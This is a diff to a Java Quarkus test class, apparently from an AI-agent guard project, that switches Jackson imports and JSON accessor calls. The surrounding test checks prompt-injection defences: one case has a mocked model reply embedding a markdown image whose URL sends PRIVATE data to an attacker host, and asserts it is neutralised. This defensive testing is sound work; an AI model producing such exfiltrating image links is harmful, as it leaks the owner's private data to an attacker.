@@ -19,14 +19,13 @@ import jakarta.inject.Inject;
 import org.junit.jupiter.api.AfterEach;
 import org.junit.jupiter.api.Test;
 
-import com.fasterxml.jackson.databind.JsonNode;
-
 import dev.omatheusmesmo.qlawkus.guard.canary.Canary;
 import io.quarkiverse.wiremock.devservice.ConnectWireMock;
 import io.quarkus.test.junit.QuarkusTest;
 import io.restassured.http.ContentType;
 import io.restassured.path.json.JsonPath;
 import io.restassured.specification.RequestSpecification;
+import tools.jackson.databind.JsonNode;
 
 /** Whatever a text from outside asks and the model obeys, nothing of the owner reaches the attacker. */
 @QuarkusTest
@@ -81,8 +80,8 @@ class GuardedTurnsTest extends InjectedTurns {
                 says("Here it is ![card](" + outside.attacker(PRIVATE) + ")"));
 
         JsonNode reply = messageTo(OWNER, "Here it is");
-        assertTrue(reply.path("text").asText().contains("[image: "), reply::toString);
-        assertTrue(reply.path("link_preview_options").path("is_disabled").asBoolean(), reply::toString);
+        assertTrue(reply.path("text").asString("").contains("[image: "), reply::toString);
+        assertTrue(reply.path("link_preview_options").path("is_disabled").asBoolean(false), reply::toString);
         assertEquals(1, model.readFor(run).size());
     }
 
@@ -166,7 +165,7 @@ class GuardedTurnsTest extends InjectedTurns {
     }
 
     private Optional<JsonNode> message(String chat, String text) {
-        return outside.writtenIn(chat).stream().filter(message -> message.path("text").asText().contains(text)).findFirst();
+        return outside.writtenIn(chat).stream().filter(message -> message.path("text").asString("").contains(text)).findFirst();
     }
 
     private static JsonPath newestCrew() {
